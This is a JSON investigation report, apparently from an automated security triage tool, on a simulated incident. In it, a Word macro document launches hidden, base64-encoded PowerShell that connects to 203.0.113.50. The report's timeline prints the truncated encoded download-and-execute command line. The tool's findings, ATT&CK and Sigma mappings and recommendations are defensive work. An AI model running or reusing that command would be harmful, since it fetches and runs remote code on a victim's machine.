@@ -1,0 +1,307 @@
+{
+ "investigation_id": "inv-encoded_powershell_download",
+ "dataset": "encoded_powershell_download",
+ "question": "What happened and what should be done?",
+ "summary": "11 validated/disputed finding(s), 5 of medium or higher severity, over 4 events in dataset 'encoded_powershell_download'. Verdict: malicious_activity_likely.",
+ "verdict": "malicious_activity_likely",
+ "findings": [
+  {
+   "finding_id": "F-151ec043d791",
+   "agent": "threat_intel",
+   "kind": "technique_context",
+   "claim": "Observed behaviour 'encoded_powershell' is consistent with ATT&CK T1059.001 PowerShell",
+   "severity": "info",
+   "confidence": 0.7,
+   "event_uids": [
+    "encoded_powershell_download:2"
+   ],
+   "citations": [
+    "attack:T1059.001#1"
+   ],
+   "attack_ids": [
+    "T1059.001"
+   ],
+   "status": "validated",
+   "notes": []
+  },
+  {
+   "finding_id": "F-15836182e752",
+   "agent": "forensics",
+   "kind": "process_network",
+   "claim": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe (pid 5244) connected to 203.0.113.50:80",
+   "severity": "medium",
+   "confidence": 0.6,
+   "event_uids": [
+    "encoded_powershell_download:3",
+    "encoded_powershell_download:4"
+   ],
+   "citations": [],
+   "attack_ids": [],
+   "status": "validated",
+   "notes": []
+  },
+  {
+   "finding_id": "F-3441162af46e",
+   "agent": "forensics",
+   "kind": "suspicious_lineage",
+   "claim": "Suspicious process lineage: encoded PowerShell command; hidden window style; download/execute cradle pattern",
+   "severity": "high",
+   "confidence": 0.55,
+   "event_uids": [
+    "encoded_powershell_download:3"
+   ],
+   "citations": [],
+   "attack_ids": [],
+   "status": "validated",
+   "notes": []
+  },
+  {
+   "finding_id": "F-3e40594aa781",
+   "agent": "threat_intel",
+   "kind": "technique_context",
+   "claim": "Observed behaviour 'encoded_powershell' is consistent with ATT&CK T1027.013 Encrypted/Encoded File",
+   "severity": "info",
+   "confidence": 0.7,
+   "event_uids": [
+    "encoded_powershell_download:3"
+   ],
+   "citations": [
+    "attack:T1027.013#0"
+   ],
+   "attack_ids": [
+    "T1027"
+   ],
+   "status": "validated",
+   "notes": []
+  },
+  {
+   "finding_id": "F-4a9f50e26a41",
+   "agent": "forensics",
+   "kind": "suspicious_lineage",
+   "claim": "Suspicious process lineage: Office application winword.exe spawned cmd.exe",
+   "severity": "high",
+   "confidence": 0.55,
+   "event_uids": [
+    "encoded_powershell_download:2"
+   ],
+   "citations": [],
+   "attack_ids": [],
+   "status": "validated",
+   "notes": []
+  },
+  {
+   "finding_id": "F-77c0b88350ce",
+   "agent": "threat_intel",
+   "kind": "technique_context",
+   "claim": "Observed behaviour 'encoded_powershell' is consistent with ATT&CK T1027.013 Encrypted/Encoded File",
+   "severity": "info",
+   "confidence": 0.7,
+   "event_uids": [
+    "encoded_powershell_download:2"
+   ],
+   "citations": [
+    "attack:T1027.013#0"
+   ],
+   "attack_ids": [
+    "T1027"
+   ],
+   "status": "validated",
+   "notes": []
+  },
+  {
+   "finding_id": "F-9c60f6529550",
+   "agent": "detection",
+   "kind": "detection_coverage",
+   "claim": "Existing Sigma rules cover T1059.001 for 'encoded_powershell': HackTool - CrackMapExec PowerShell Obfuscation; Execution of Powershell Script in Public Folder; HackTool - CrackMapExec Execution",
+   "severity": "info",
+   "confidence": 0.7,
+   "event_uids": [
+    "encoded_powershell_download:2"
+   ],
+   "citations": [
+    "sigma:6f8b3439-a203-45dc-a88b-abf57ea15ccf#0",
+    "sigma:fb9d3ff7-7348-46ab-af8c-b55f5fbf39b4#0",
+    "sigma:42a993dd-bb3e-48c8-b372-4d6684c4106c#0"
+   ],
+   "attack_ids": [
+    "T1059.001"
+   ],
+   "status": "validated",
+   "notes": []
+  },
+  {
+   "finding_id": "F-af6964f5f34f",
+   "agent": "threat_intel",
+   "kind": "technique_context",
+   "claim": "Observed behaviour 'encoded_powershell' is consistent with ATT&CK T1059.001 PowerShell",
+   "severity": "info",
+   "confidence": 0.7,
+   "event_uids": [
+    "encoded_powershell_download:3"
+   ],
+   "citations": [
+    "attack:T1059.001#1"
+   ],
+   "attack_ids": [
+    "T1059.001"
+   ],
+   "status": "validated",
+   "notes": []
+  },
+  {
+   "finding_id": "F-bd8f7888fc12",
+   "agent": "forensics",
+   "kind": "encoded_powershell",
+   "claim": "Encoded PowerShell command: encoded PowerShell command; hidden window style; download/execute cradle pattern",
+   "severity": "high",
+   "confidence": 0.55,
+   "event_uids": [
+    "encoded_powershell_download:2"
+   ],
+   "citations": [],
+   "attack_ids": [
+    "T1059.001",
+    "T1027"
+   ],
+   "status": "validated",
+   "notes": []
+  },
+  {
+   "finding_id": "F-be3524502b80",
+   "agent": "detection",
+   "kind": "detection_coverage",
+   "claim": "Existing Sigma rules cover T1027 for 'encoded_powershell': Invoke-Obfuscation Via Stdin; Invoke-Obfuscation STDIN+ Launcher; Invoke-Obfuscation CLIP+ Launcher",
+   "severity": "info",
+   "confidence": 0.7,
+   "event_uids": [
+    "encoded_powershell_download:2"
+   ],
+   "citations": [
+    "sigma:9c14c9fa-1a63-4a64-8e57-d19280559490#0",
+    "sigma:6c96fc76-0eb1-11eb-adc1-0242ac120002#0",
+    "sigma:b222df08-0e07-11eb-adc1-0242ac120002#0"
+   ],
+   "attack_ids": [
+    "T1027"
+   ],
+   "status": "validated",
+   "notes": []
+  },
+  {
+   "finding_id": "F-ebccac94d3fc",
+   "agent": "forensics",
+   "kind": "encoded_powershell",
+   "claim": "Encoded PowerShell command: encoded PowerShell command; hidden window style; download/execute cradle pattern",
+   "severity": "high",
+   "confidence": 0.55,
+   "event_uids": [
+    "encoded_powershell_download:3"
+   ],
+   "citations": [],
+   "attack_ids": [
+    "T1059.001",
+    "T1027"
+   ],
+   "status": "validated",
+   "notes": []
+  }
+ ],
+ "rejected_findings": [],
+ "timeline_markdown": "| Time (UTC) | Host | Event | Notes | Ref |\n|---|---|---|---|---|\n| 2025-03-10 09:00:00 | ws02 | CORP\\dave started C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE (pid 4120) from C:\\Windows\\explorer.exe: \"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\" /n invoice.docm |  | `encoded_powershell_download:1` |\n| 2025-03-10 09:01:00 | ws02 | CORP\\dave started C:\\Windows\\System32\\cmd.exe (pid 5200) from C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE: cmd.exe /c powershell -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbw | encoded_powershell | `encoded_powershell_download:2` |\n| 2025-03-10 09:01:06 | ws02 | CORP\\dave started C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe (pid 5244) from C:\\Windows\\System32\\cmd.exe: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAU | encoded_powershell, process_network | `encoded_powershell_download:3` |\n| 2025-03-10 09:01:30 | ws02 | C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe connected to 203.0.113.50:80 | process_network | `encoded_powershell_download:4` |",
+ "recommendations": [
+  {
+   "action": "Inspect the destination host/port from the originating process; consider egress filtering.",
+   "finding_ids": [
+    "F-15836182e752"
+   ],
+   "mode": "recommendation_only"
+  },
+  {
+   "action": "Investigate the parent application and the originating file; consider blocking Office child-process creation (ASR).",
+   "finding_ids": [
+    "F-3441162af46e",
+    "F-4a9f50e26a41"
+   ],
+   "mode": "recommendation_only"
+  },
+  {
+   "action": "Isolate the host for triage; collect the decoded command and parent document for analysis (do not execute).",
+   "finding_ids": [
+    "F-bd8f7888fc12",
+    "F-ebccac94d3fc"
+   ],
+   "mode": "recommendation_only"
+  }
+ ],
+ "limitations": [
+  "Confidence scores are heuristic, not calibrated probabilities.",
+  "Knowledge retrieval mode: sparse BM25 + exact identifiers only.",
+  "Sigma rules were mapped to techniques only; none were executed against the logs."
+ ],
+ "human_review": {
+  "approved": true,
+  "reviewer": "cli-auto",
+  "notes": "",
+  "rejected_finding_ids": []
+ },
+ "iterations": 2,
+ "agent_runs": [
+  {
+   "agent": "detection",
+   "iteration": 1,
+   "status": "error",
+   "n_findings": 0,
+   "error": "ProgrammingError: SQLite objects created in a thread can only be used in that same thread. The object was created in thread id 24016 and this is thread id 22540.",
+   "detail": {}
+  },
+  {
+   "agent": "forensics",
+   "iteration": 1,
+   "status": "error",
+   "n_findings": 0,
+   "error": "ProgrammingError: SQLite objects created in a thread can only be used in that same thread. The object was created in thread id 24016 and this is thread id 27980.",
+   "detail": {}
+  },
+  {
+   "agent": "threat_intel",
+   "iteration": 1,
+   "status": "error",
+   "n_findings": 0,
+   "error": "ProgrammingError: SQLite objects created in a thread can only be used in that same thread. The object was created in thread id 24016 and this is thread id 26864.",
+   "detail": {}
+  },
+  {
+   "agent": "detection",
+   "iteration": 2,
+   "status": "ok",
+   "n_findings": 2,
+   "error": null,
+   "detail": {
+    "coverage_gaps": [],
+    "rules_executed": false
+   }
+  },
+  {
+   "agent": "forensics",
+   "iteration": 2,
+   "status": "ok",
+   "n_findings": 5,
+   "error": null,
+   "detail": {
+    "events": 4,
+    "correlations": 3,
+    "lineage_anomalies": 2
+   }
+  },
+  {
+   "agent": "threat_intel",
+   "iteration": 2,
+   "status": "ok",
+   "n_findings": 4,
+   "error": null,
+   "detail": {
+    "unresolved_techniques": []
+   }
+  }
+ ]
+}
